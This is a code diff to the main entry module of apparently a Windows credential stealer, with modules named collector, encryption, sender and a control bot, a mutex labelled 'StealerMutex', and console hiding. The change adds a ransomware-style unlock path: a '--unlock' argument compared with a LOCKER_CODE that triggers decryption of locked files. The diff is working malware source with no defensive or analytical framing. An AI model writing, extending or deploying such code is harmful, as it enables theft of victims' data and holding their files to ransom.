@@ -3,6 +3,7 @@ import asyncio
 import threading
 import time
 import os
+import sys
 import signal
 import ctypes
 
@@ -13,10 +14,11 @@ import collector
 import encryption
 import sender
 import bot as botmod
-from config import ADMIN_ID, validate
+from config import ADMIN_ID, LOCKER_CODE, validate
 
 
 MUTEX_NAME = f"Global\\StealerMutex_{hwid()}"
+
 
 def acquire_single_instance() -> bool:
     try:
@@ -58,10 +60,25 @@ def shutdown(signum, frame):
     os._exit(0)
 
 
+def handle_unlock():
+    if len(sys.argv) >= 3 and sys.argv[1] == "--unlock":
+        if sys.argv[2].strip() == LOCKER_CODE:
+            import file_locker
+            n = file_locker.decrypt_all()
+            print(f"unlocked: {n}")
+        else:
+            print("wrong code")
+        sys.exit(0)
+
+
 def main():
+    handle_unlock()
+
     validate()
+
     if not acquire_single_instance():
         return
+
     hide_console()
 
     try:
